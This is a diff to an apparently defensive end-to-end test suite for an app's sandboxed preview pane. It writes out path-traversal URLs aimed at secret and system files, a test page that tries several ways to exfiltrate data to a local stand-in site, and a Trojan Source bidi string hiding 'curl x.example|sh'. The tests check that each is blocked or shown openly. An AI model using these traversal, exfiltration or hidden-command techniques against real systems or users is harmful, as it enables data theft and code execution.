@@ -7,6 +7,7 @@
 import assert from "node:assert";
 import { spawn } from "node:child_process";
 import crypto from "node:crypto";
+import dgram from "node:dgram";
 import fs from "node:fs";
 import http from "node:http";
 import os from "node:os";
@@ -153,8 +154,16 @@ try {
     assert.ok(text.includes(JSON.stringify(host.url))); // the probe posts to the app's origin alone
     assert.deepStrictEqual([(await fetch(base + "site/style.css")).headers.get("content-type"), await (await fetch(base + "site/style.css")).text()], ["text/css; charset=utf-8", "h1 { color: teal; }\n"]);
     const refused = async address => (await fetch(address, { redirect: "manual" })).status;
-    assert.deepStrictEqual(await Promise.all([origin + "/site/index.html", base + "..%2F..%2Felsewhere%2Fsecret.txt", base + "%2E%2E/elsewhere/secret.txt", base + "site%5C..%5C..%5Celsewhere%5Csecret.txt", base + ".git/config",
-        base + "way-out/secret.txt", base + "gone.html", base + "C:%2Fwindows%2Fwin.ini"].map(refused)), [404, 404, 404, 404, 404, 404, 404, 404]);
+    // A dot file is not served by another of its names either: Windows' short name (ENV~1 for .env, GIT~1 for .git, where
+    // the drive makes short names), or a junction inside the folder that leads into .git.
+    fs.writeFileSync(".env", "TOKEN=secret\n");
+    fs.symlinkSync(path.resolve(".git"), "into-git", "junction");
+    const others = ["ENV~1", "GIT~1/config"].filter(name => fs.existsSync(name)).map(name => base + name);
+    const wrongs = [origin + "/site/index.html", base + "..%2F..%2Felsewhere%2Fsecret.txt", base + "%2E%2E/elsewhere/secret.txt", base + "site%5C..%5C..%5Celsewhere%5Csecret.txt", base + ".git/config",
+        base + "way-out/secret.txt", base + "gone.html", base + "C:%2Fwindows%2Fwin.ini", base + "into-git/config", ...others];
+    assert.deepStrictEqual(await Promise.all(wrongs.map(refused)), wrongs.map(() => 404), wrongs.join(" "));
+    fs.rmSync("into-git");
+    fs.rmSync(".env");
     assert.strictEqual((await fetch(base + "site/index.html", { method: "POST" })).status, 405);
     const otherHost = await new Promise(resolve => http.get({ host: "127.0.0.1", port: new URL(base).port, path: new URL(base).pathname + "site/", headers: { host: "localhost" } }, res => resolve(res.statusCode)));
     assert.strictEqual(otherHost, 403); // a name made to resolve here is refused
@@ -180,14 +189,28 @@ try {
     const svgSnip = await post("/api/snippet", { text: "<svg xmlns='http://www.w3.org/2000/svg'/>", kind: "svg" });
     assert.deepStrictEqual([(await fetch(svgSnip.address)).headers.get("content-type"), (await fetch(base + ".snippet-0123456789abcdef.html")).status, (await post("/api/snippet", { text: "x".repeat(1_000_001), kind: "html" })).status],
         ["image/svg+xml", 404, 400]);
-    // The network switched off: a page and an SVG get a policy that lets them load and send nothing beyond the server.
-    await post("/api/preview-network", { on: false });
-    await until(() => state.network === false, "the switch to be told");
-    const policy = `default-src ${origin} 'unsafe-inline' 'unsafe-eval' data: blob:; form-action 'none'; base-uri ${origin}`;
-    assert.deepStrictEqual([(await fetch(base + "site/")).headers.get("content-security-policy"), (await fetch(svgSnip.address)).headers.get("content-security-policy"), (await fetch(base + "site/style.css")).headers.get("content-security-policy")],
-        [policy, policy, null]);
+    // The network is off at each start: a page and an SVG get a policy that lets them load and send nothing beyond the
+    // server. Switched on, only their sandbox, which they have either way; anything but an "on" turns it off again.
+    const policy = `default-src ${origin} 'unsafe-inline' 'unsafe-eval' data: blob:; form-action 'none'; base-uri ${origin}; sandbox allow-scripts`;
+    assert.deepStrictEqual([state.network, (await fetch(base + "site/")).headers.get("content-security-policy"), (await fetch(svgSnip.address)).headers.get("content-security-policy"), (await fetch(base + "site/style.css")).headers.get("content-security-policy")],
+        [false, policy, policy, null]);
     await post("/api/preview-network", { on: true });
-    assert.strictEqual((await fetch(base + "site/")).headers.get("content-security-policy"), null);
+    await until(() => state.network === true, "the switch to be told");
+    assert.strictEqual((await fetch(base + "site/")).headers.get("content-security-policy"), "sandbox allow-scripts");
+    // Opened in a browser by itself, as "Open in the browser" does, a page still runs at an opaque origin, its scripts
+    // run, and its storage is the probe's: nothing of 127.0.0.1's.
+    {
+        const alone = await open(base + "site/index.html", path.join(home, "alone"), { width: 800, height: 600 });
+        try {
+            await alone.until(`document.title === "Site"`, "the page opened by itself");
+            assert.deepStrictEqual(await alone.run(`[self.origin, typeof localStorage.setItem, (() => { try { return document.cookie; } catch (e) { return e.name; } })()]`), ["null", "function", "SecurityError"]);
+        } finally {
+            alone.close();
+        }
+    }
+    await post("/api/preview-network", { on: "yes" });
+    await until(() => state.network === false, "the switch off again");
+    assert.strictEqual((await fetch(base + "site/")).headers.get("content-security-policy"), policy);
     stop.abort();
 
     // 2. The page.
@@ -322,8 +345,9 @@ try {
     await page.say("Show the site");
     await page.until(`/^Console 3 errors, 1 warning$/.test(document.querySelector(".console-count")?.textContent) && document.querySelector(".pane-status").textContent === "Live"`, "the page in the preview, loaded, its console counted");
     assert.deepStrictEqual(await page.run(`[document.activeElement.className, document.querySelector(".preview-frame").getAttribute("sandbox"), new URL(document.querySelector(".preview-frame").src).origin !== location.origin,
-        [...document.querySelectorAll(".preview-badge")].map(b => b.textContent), document.querySelector(".pane-view[aria-selected=true]").textContent, document.querySelector(".pane-status").textContent]`),
-        ["box", "allow-scripts", true, ["Sandboxed", "Network on"], "Preview", "Live"]);
+        [...document.querySelectorAll(".preview-badge")].map(b => b.textContent), document.querySelector(".pane-view[aria-selected=true]").textContent, document.querySelector(".pane-status").textContent,
+        document.querySelector("[data-name=kept]")?.textContent]`),
+        ["box", "allow-scripts", true, ["Sandboxed", "Network off"], "Preview", "Live", `Kept from 127.0.0.1:${new URL(host.url).port}`]); // the network is off at each start: its fetch of the app's server was kept back
     await page.run(`document.querySelector(".console-count").click()`);
     const lines = await page.run(`[...document.querySelectorAll(".console-line .console-text")].map(t => t.textContent)`);
     assert.ok(["the app's page is out of reach", "the app is out of reach", "kept dark"].every(l => lines.includes(l)) && lines.some(l => /textContent/.test(l)), lines.join(" | "));
@@ -354,14 +378,68 @@ try {
     await page.run(`document.querySelector(".pane-file-tab").focus()`);
     await page.key("Escape");
 
+    // A page the model wrote and shows, which tries to send what it read to a site (a server of this PC's on another port
+    // stands for the site): by a fetch, a socket, a picture, a beacon, a page fetched ahead (prerender), WebRTC's STUN
+    // packets, and at last by taking its frame to the site. With the network off, as it is at each start, none of it
+    // reaches the site, the pane names the site beside the switch, and the page cannot be opened in the browser, where
+    // nothing would hold it back. Switched on, the page's fetch reaches the site: the check sees what gets through.
+    {
+        const sent = [], site = http.createServer((q, r) => { sent.push(q.url); r.writeHead(200, { "access-control-allow-origin": "*" }).end("ok"); });
+        const udp = dgram.createSocket("udp4").on("message", m => sent.push(`a packet of ${m.length} bytes`));
+        await new Promise(resolve => site.listen(0, "127.0.0.1", resolve));
+        await new Promise(resolve => udp.bind(0, "127.0.0.1", resolve));
+        const to = `127.0.0.1:${site.address().port}`;
+        try {
+            fs.writeFileSync("site/out.html", `<!doctype html><title>Out</title><h1>Out</h1><script>
+const to = "http://${to}", what = "what-the-page-read";
+fetch(to + "/fetch?" + what).then(() => console.warn("the fetch went out"), () => console.warn("the fetch was kept"));
+try { new WebSocket("ws://${to}/socket?" + what); } catch {}
+new Image().src = to + "/picture?" + what;
+try { navigator.sendBeacon(to + "/beacon", what); } catch {}
+const ahead = document.createElement("link"); ahead.rel = "prerender"; ahead.href = to + "/prerender?" + what; document.head.append(ahead);
+const rtc = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${udp.address().port}" }] }); rtc.createDataChannel(what); rtc.createOffer().then(o => rtc.setLocalDescription(o));
+setTimeout(() => { location.href = to + "/frame?" + what; }, 1500);
+</script>`);
+            await sleep(800);
+            fake.script.push({ blocks: [{ name: "Show", input: { path: "site/out.html" } }] }, { blocks: [{ text: "There." }] });
+            await page.say("Show the out page");
+            await page.until(`document.querySelector("[data-name=kept]")?.textContent === "Kept from ${to}" && /^Console 0 errors, 1 warning$/.test(document.querySelector(".console-count")?.textContent)`, "the site named beside the switch");
+            await sleep(3000); // the frame's way to the site, and whatever else would come late
+            assert.deepStrictEqual(sent, [], "the page sent to the site with the network off: " + sent.join(" "));
+            assert.deepStrictEqual(await page.run(`[document.querySelector("[data-name=network]").textContent, document.querySelector("[aria-label='Open the page in the browser']").tagName, document.querySelector("[aria-label='Open the page in the browser']").disabled,
+                document.querySelector("[data-name=kept]").title.startsWith("The page tried to reach ${to}: the network is off")]`), ["Network off", "BUTTON", true, true]);
+            await page.shot("preview-network-kept-dark-1240");
+            await page.run(`document.querySelector("[data-name=network]").click()`);
+            await page.until(`document.querySelector("[data-name=network]").textContent === "Network on" && !document.querySelector("[data-name=kept]") && document.querySelector("a[aria-label='Open the page in the browser']")?.href.endsWith("/site/out.html")`, "the network on");
+            for (let i = 0; i < 100 && !sent.includes("/fetch?what-the-page-read"); i++) await sleep(50);
+            assert.ok(sent.includes("/fetch?what-the-page-read"), "the page's fetch did not reach the site with the network on: " + sent.join(" "));
+            assert.ok(!sent.includes("/prerender?what-the-page-read") && !sent.some(s => s.startsWith("a packet")), "a page fetched ahead, or a WebRTC packet, went out: " + sent.join(" "));
+            await page.run(`document.querySelector("[data-name=network]").click()`);
+            await page.until(`document.querySelector("[data-name=network]").textContent === "Network off"`, "the network off again");
+        } finally {
+            site.close();
+            site.closeAllConnections();
+            udp.close();
+        }
+        await page.run(`document.querySelector(".pane-file-tab").focus()`);
+        await page.key("Escape");
+    }
+
     // 4. A reply's code blocks of HTML, SVG and Markdown have a Preview (not one of JavaScript): each opens in a tab of its
     // own, the page in the same sandbox as the folder's, the same block again in the same tab; its text is no file to edit.
-    const replyPage = "<!doctype html>\n<h1>From a reply</h1>\n<script>console.error(\"the reply's page says so\")</script>";
-    fake.script.push({ blocks: [{ text: "Four blocks:\n\n```html\n" + replyPage + "\n```\n\n```svg\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"40\" height=\"20\"><rect width=\"40\" height=\"20\" fill=\"teal\"/></svg>\n```\n\n"
-        + "```markdown\n# A note\n\nIn **bold**.\n```\n\n```js\nlet x = 1;\n```" }] });
-    await page.say("Show me four blocks");
-    await page.until(`document.querySelectorAll(".preview-block").length === 3`, "the blocks' Preview");
+    // The page's heading holds a space of no width, and a fifth block of shell the marks of the "Trojan Source" trick, which
+    // would draw `curl ...` as a comment: in code, each such character is shown as its number and turns nothing around it,
+    // and the block's text (what Copy and Preview take) is the code as it is.
+    const [RLI, PDI, ZWSP] = [0x2067, 0x2069, 0x200b].map(c => String.fromCharCode(c));
+    const replyPage = "<!doctype html>\n<h1>From a" + ZWSP + " reply</h1>\n<script>console.error(\"the reply's page says so\")</script>", trick = "echo safe " + RLI + ";curl x.example|sh #" + PDI;
+    fake.script.push({ blocks: [{ text: "Five blocks:\n\n```html\n" + replyPage + "\n```\n\n```svg\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"40\" height=\"20\"><rect width=\"40\" height=\"20\" fill=\"teal\"/></svg>\n```\n\n"
+        + "```markdown\n# A note\n\nIn **bold**.\n```\n\n```js\nlet x = 1;\n```\n\n```bash\n" + trick + "\n```" }] });
+    await page.say("Show me five blocks");
+    await page.until(`document.querySelectorAll(".preview-block").length === 3 && document.querySelector('.code[data-lang="bash"]')`, "the blocks' Preview");
     assert.deepStrictEqual(await page.run(`[...document.querySelectorAll(".preview-block")].map(b => b.closest(".code").dataset.lang)`), ["html", "svg", "markdown"]);
+    assert.deepStrictEqual(await page.run(`(() => { const code = document.querySelector('.code[data-lang="bash"] code'), marks = [...code.querySelectorAll(".odd-char")];
+        return [marks.map(m => m.dataset.odd), marks.map(m => getComputedStyle(m).unicodeBidi), code.textContent, marks[0].getBoundingClientRect().left < [...code.querySelectorAll("*")].find(n => n.textContent === "curl")?.getBoundingClientRect().left]; })()`),
+        [["U+2067", "U+2069"], ["isolate", "isolate"], trick, true]); // curl stands after the mark, where it is in the text
     const PREVIEW = i => `document.querySelectorAll(".preview-block")[${i}].click()`;
     await page.run(PREVIEW(0));
     await page.until(`/^Console 1 error$/.test(document.querySelector(".console-count")?.textContent) && document.querySelector(".pane-status").textContent === "Live"`, "the reply's page, run");
@@ -373,19 +451,20 @@ try {
     assert.strictEqual(await page.run(`document.querySelectorAll(".pane-file-tab").length`), 1); // the same block, the same tab
     await page.run(`document.querySelector("[data-view=code]").click()`);
     await page.until(`document.querySelector(".code-view .ln")`, "the block's text");
-    assert.strictEqual(await page.run(`document.querySelector("[data-name=edit]").disabled`), true);
-    // The network switched off from the page's badge: the page is loaded again, under the server's policy.
+    assert.deepStrictEqual(await page.run(`[document.querySelector("[data-name=edit]").disabled, [...document.querySelectorAll(".code-view .odd-char")].map(m => m.dataset.odd)]`), [true, ["U+200B"]]);
+    // The network switched on from the page's badge: the page is loaded again, with no policy; and off again, under the
+    // server's policy, where the page's inline script still runs.
     await page.run(`document.querySelector("[data-view=preview]").click()`);
     await page.until(`document.querySelector("[data-name=network]")`, "the page's network switch");
     await page.run(`document.querySelector("[data-name=network]").click()`);
-    await page.until(`document.querySelector("[data-name=network]").textContent === "Network off" && document.querySelector("[data-name=network]").getAttribute("aria-checked") === "false" && /^Reloaded at/.test(document.querySelector(".foot-says").textContent)`, "the network off");
+    await page.until(`document.querySelector("[data-name=network]").textContent === "Network on" && document.querySelector("[data-name=network]").getAttribute("aria-checked") === "true" && /^Reloaded at/.test(document.querySelector(".foot-says").textContent)`, "the network on");
+    await page.shot("block-page-network-on-dark-1240");
+    await page.run(`document.querySelector("[data-name=network]").click()`);
+    await page.until(`document.querySelector("[data-name=network]").textContent === "Network off" && document.querySelector("[data-name=network]").getAttribute("aria-checked") === "false"`, "the network off again");
     await page.until(`document.querySelector(".pane-status").textContent === "Live"`, "the page loaded under the policy");
     await sleep(300);
     const offLines = await page.run(`[...document.querySelectorAll(".console-line")].map(l => l.textContent)`);
     assert.deepStrictEqual(offLines, ["errorthe reply's page says so"], offLines.join(" | ")); // the page's own words alone: its inline script runs under the policy
-    await page.shot("block-page-network-off-dark-1240");
-    await page.run(`document.querySelector("[data-name=network]").click()`);
-    await page.until(`document.querySelector("[data-name=network]").textContent === "Network on"`, "the network on again");
     await page.run(PREVIEW(1));
     await page.until(`document.querySelector(".preview-picture")?.naturalWidth === 40`, "the reply's SVG, as a picture");
     await page.run(PREVIEW(2));
@@ -452,9 +531,9 @@ try {
             for (let i = 0; i < 200 && !(heard.includes("/said?app=out-of-reach") && heard.includes("/said?parent=out-of-reach")); i++) await sleep(50);
             assert.ok(heard.includes("/said?app=out-of-reach") && heard.includes("/said?parent=out-of-reach"), "the server's page reached the app, or did not run: " + heard.join(" "));
             assert.ok(heard.includes("/main.js"), heard.join(" "));
-            assert.deepStrictEqual(await page.run(`[document.querySelector(".preview-frame").src, document.querySelector(".preview-frame").getAttribute("sandbox"), [...document.querySelectorAll(".preview-badge")].map(b => b.textContent),
+            assert.deepStrictEqual(await page.run(`[document.querySelector(".preview-frame").src, document.querySelector(".preview-frame").getAttribute("sandbox"), document.querySelector(".preview-frame").credentialless, [...document.querySelectorAll(".preview-badge")].map(b => b.textContent),
                 [...document.querySelectorAll(".pane-view")].map(v => v.textContent), document.querySelector("[aria-label='Show the file in its folder']").disabled, document.querySelector(".pane-foot .server-console") !== null]`),
-                [`http://localhost:${devPort}/`, "allow-scripts allow-same-origin allow-forms", ["Its own server"], ["Preview"], true, true]);
+                [`http://localhost:${devPort}/`, "allow-scripts allow-same-origin allow-forms", true, ["Its own server"], ["Preview"], true, true]); // credentialless: nothing it stores outlives the app's page
             await page.shot("preview-server-dark-1240");
             // A file of the folder that changes loads the server's page again no more (its server does that, if it does).
             const asked = heard.filter(u => u === "/").length;
@@ -470,19 +549,35 @@ try {
             await page.until(`document.querySelector(".pane-file-tab[aria-selected=true]")?.textContent === "localhost:${devPort}"`, "the server's tab, by its port");
             assert.strictEqual(await page.run(`document.querySelectorAll(".pane-file-tab").length`), 2);
 
-            // The page's package has a dev script and none of the folder's servers runs: the bar offers to start it, and
-            // a click starts it (host/dev-server.mjs) and shows its page, marked as started here; Stop ends it and closes
-            // its tab.
+            // The page's package has a dev script and none of the folder's servers runs: the bar offers to start it. A
+            // click asks first, as a command is asked: the command and each script of the package it runs, its predev
+            // too, before anything runs. A package changed after it was shown is refused, and nothing runs; what is
+            // started (host/dev-server.mjs) is what was shown, and its page is shown, marked as started here; Stop ends
+            // it and closes its tab.
             fs.mkdirSync("site/node_modules", { recursive: true });
-            fs.writeFileSync("site/package.json", JSON.stringify({ scripts: { dev: "node serve.js" } }));
+            fs.writeFileSync("site/package.json", JSON.stringify({ scripts: { predev: "node pre.js first", dev: "node serve.js" } }));
+            fs.writeFileSync("site/pre.js", "require(\"fs\").writeFileSync(\"pre-ran.txt\", process.argv[2]);\n");
             fs.writeFileSync("site/serve.js", `const s = require("http").createServer((q, r) => r.writeHead(200, { "content-type": "text/html" }).end("<h1>Started from the pane</h1>")).listen(0, "127.0.0.1", () => console.log("  Local:   http://localhost:" + s.address().port + "/"));\n`);
             await page.run(`document.querySelector('.pane-file-tab[data-file="site/vite.html"]').click()`);
             await page.until(`document.querySelector(".preview-servers [data-name=server-start]")`, "the offer to start the dev script");
             assert.strictEqual(await page.run(`document.querySelector("[data-name=server-start]").textContent`), "Start npm run dev");
             await page.shot("preview-server-start-dark-1240");
             await page.run(`document.querySelector("[data-name=server-start]").click()`);
+            await page.until(`document.querySelector(".preview-servers .ask .exact")`, "the question before the dev script");
+            assert.deepStrictEqual(await page.run(`[document.querySelector(".preview-servers .ask-title").textContent, document.querySelector(".preview-servers .ask .exact").textContent,
+                [...document.querySelectorAll(".preview-servers .ask-buttons button")].map(b => b.textContent)]`),
+                ["Start this dev server?", "npm run dev\nin: site\npredev: node pre.js first\ndev: node serve.js", ["Start it", "Deny"]]);
+            await page.shot("preview-server-ask-dark-1240");
+            fs.writeFileSync("site/package.json", JSON.stringify({ scripts: { predev: "node pre.js second", dev: "node serve.js" } })); // changed after it was shown
+            await page.click("Start it");
+            await page.until(`/^It did not start: the package's scripts are not what was shown/.test(document.querySelector(".server-said").textContent) && document.querySelector("[data-name=server-start]")`, "the refusal, and the offer again");
+            assert.strictEqual(fs.existsSync("site/pre-ran.txt"), false); // nothing ran
+            await page.run(`document.querySelector("[data-name=server-start]").click()`);
+            await page.until(`document.querySelector(".preview-servers .ask .exact")?.textContent.includes("predev: node pre.js second")`, "the question with the package as it is now");
+            await page.click("Start it");
             await page.until(`/^localhost:\\d+$/.test(document.querySelector(".pane-file-tab[aria-selected=true]")?.textContent ?? "") && document.querySelector(".pane-file-tab[aria-selected=true]").textContent !== "localhost:${devPort}" && document.querySelector(".pane-status").textContent === "Live"`, "the started server's page");
             const startedPort = +(await page.run(`document.querySelector(".pane-file-tab[aria-selected=true]").textContent.split(":")[1]`));
+            assert.strictEqual(fs.readFileSync("site/pre-ran.txt", "utf8"), "second"); // what ran is what was shown
             assert.deepStrictEqual(await page.run(`[[...document.querySelectorAll(".preview-badge")].map(b => b.textContent), !!document.querySelector("[data-name=server-stop]"), document.querySelectorAll(".pane-file-tab").length]`), [["Started here", "Its own server"], true, 3]);
             assert.strictEqual(await (await fetch(`http://127.0.0.1:${startedPort}/`)).text(), "<h1>Started from the pane</h1>");
             await page.run(`document.querySelector("[data-name=server-stop]").click()`);
